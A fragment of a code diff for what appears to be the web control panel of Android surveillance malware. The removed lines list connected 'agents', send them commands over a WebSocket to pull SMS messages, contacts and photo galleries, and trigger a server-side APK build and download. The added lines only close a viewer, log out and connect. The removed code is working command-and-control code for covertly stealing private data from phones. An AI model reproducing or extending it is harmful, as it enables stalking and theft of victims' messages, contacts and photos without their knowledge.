-  document.getElementById('gallery-loading').style.display='block';
-  document.getElementById('gallery-img').style.display='none';
-  document.getElementById('btn-prev').disabled=true;
-  document.getElementById('btn-next').disabled=true;
-  if(ws&&ws.readyState===WebSocket.OPEN)
-    ws.send(JSON.stringify({type:'command',target:currentDevice,action:'get_gallery',index:galleryIndex+dir}));
-}
+        function closeGallery() {
+            document.getElementById("gallery-viewer").style.display = "none";
+            currentGalleryDevice = null;
+        }
 
-function renderDevices(devices){
-  let container=document.getElementById('devices');
-  let count=document.getElementById('node-count');
-  count.textContent=devices.length+(devices.length===1?' node':' nodes');
-  if(devices.length===0){container.innerHTML='<div class="no-dev">No devices connected<br>waiting for agents…</div>';return;}
-  container.innerHTML='';
-  devices.forEach(dev=>{
-    let div=document.createElement('div');
-    div.className='dev-card';
-    div.innerHTML=`
-      <div class="dev-head">
-        <span class="${dev.online?'dot-on':'dot-off'}"></span>
-        <span class="dev-id">${dev.id}</span>
-        <span class="${dev.online?'badge-on':'badge-off'}">${dev.online?'online':'offline'}</span>
-      </div>
-      <div class="cmd-grid">
-        <button class="cmd" onclick="sendCmd('${dev.id}','get_sms')">
-          <svg viewBox="0 0 16 16" fill="none"><path d="M2 3h12v8H9l-3 2v-2H2V3z" stroke="currentColor" stroke-width="1.3" stroke-linejoin="round"/></svg>SMS
-        </button>
-        <button class="cmd" onclick="sendCmd('${dev.id}','get_contacts')">
-          <svg viewBox="0 0 16 16" fill="none"><circle cx="8" cy="6" r="2.8" stroke="currentColor" stroke-width="1.3"/><path d="M2 14c0-3 2.7-5.5 6-5.5s6 2.5 6 5.5" stroke="currentColor" stroke-width="1.3" stroke-linecap="round"/></svg>Contacts
-        </button>
-        <button class="cmd" onclick="sendCmd('${dev.id}','get_gallery')">
-          <svg viewBox="0 0 16 16" fill="none"><rect x="1" y="2" width="14" height="12" rx="2" stroke="currentColor" stroke-width="1.3"/><circle cx="5" cy="6" r="1.4" stroke="currentColor" stroke-width="1.3"/><path d="M1 12l4-4 3 3 2-2 5 5" stroke="currentColor" stroke-width="1.3" stroke-linecap="round" stroke-linejoin="round"/></svg>Gallery
-        </button>
-      </div>`;
-    container.appendChild(div);
-  });
-}
+        function logout() {
+            if (ws) ws.close();
+            window.location.href = "/"; // Adjust to your login route
+        }
 
-function sendCmd(deviceId,action){
-  currentDevice=deviceId;
-  if(action==='get_gallery'){
-    galleryIndex=0;galleryWaiting=true;
-    document.getElementById('panel-title').innerHTML='<svg width="13" height="13" viewBox="0 0 14 14" fill="none"><rect x="1" y="1" width="12" height="12" rx="2" stroke="currentColor" stroke-width="1.3"/><circle cx="4.5" cy="4.5" r="1.4" stroke="currentColor" stroke-width="1.3"/><path d="M1 10l3-3 2 2 3-3 4 4" stroke="currentColor" stroke-width="1.3" stroke-linecap="round" stroke-linejoin="round"/></svg> GALLERY';
-    document.getElementById('output-box').style.display='none';
-    document.getElementById('gallery-viewer').style.display='flex';
-    document.getElementById('gallery-loading').style.display='block';
-    document.getElementById('gallery-img').style.display='none';
-    document.getElementById('gallery-counter').textContent='— / —';
-    document.getElementById('btn-prev').disabled=true;
-    document.getElementById('btn-next').disabled=true;
-  }else{
-    showTerminal('→ sending '+action+' to '+deviceId+'…');
-  }
-  if(ws&&ws.readyState===WebSocket.OPEN)
-    ws.send(JSON.stringify({type:'command',target:deviceId,action:action,index:0}));
-}
-
-function clearOutput(){
-  document.getElementById('output-box').innerHTML='<span class="idle">Waiting for data…</span>';
-  document.getElementById('output-box').style.display='block';
-  document.getElementById('gallery-viewer').style.display='none';
-  document.getElementById('panel-title').innerHTML='<svg width="13" height="13" viewBox="0 0 14 14" fill="none"><rect x="1" y="2" width="12" height="10" rx="2" stroke="currentColor" stroke-width="1.3"/><path d="M4 5l2 2-2 2M7 9h3" stroke="currentColor" stroke-width="1.3" stroke-linecap="round" stroke-linejoin="round"/></svg> TERMINAL';
-  currentDevice=null;galleryIndex=0;
-}
-
-async function buildApk(){
-  let btn=document.getElementById('build-btn');
-  let status=document.getElementById('build-status');
-  btn.disabled=true;
-  status.textContent='Initializing…';
-  status.style.color='var(--cyan)';
-  let res=await fetch('/api/build',{method:'POST',headers:{'Content-Type':'application/json','X-Token':sessionToken}});
-  let data=await res.json();
-  if(!res.ok){status.textContent='Error: '+(data.error||'build failed');status.style.color='var(--rose)';btn.disabled=false;return;}
-  let dots=0;
-  buildPolling=setInterval(async()=>{
-    dots=(dots+1)%4;
-    status.textContent='Building'+'.'.repeat(dots);
-    let r=await fetch('/api/build/status',{headers:{'X-Token':sessionToken}});
-    let s=await r.json();
-    if(s.status==='done'){
-      clearInterval(buildPolling);
-      status.textContent='Ready — downloading…';
-      status.style.color='var(--emerald)';
-      window.location.href='/api/build/download?token='+sessionToken;
-      btn.disabled=false;
-    }else if(s.status==='error'){
-      clearInterval(buildPolling);
-      status.textContent='Error: '+(s.error||'build failed');
-      status.style.color='var(--rose)';
-      btn.disabled=false;
-    }
-  },5000);
-}
-</script>
+        // Initialize
+        connect();
+    </script>
 </body>
 </html>
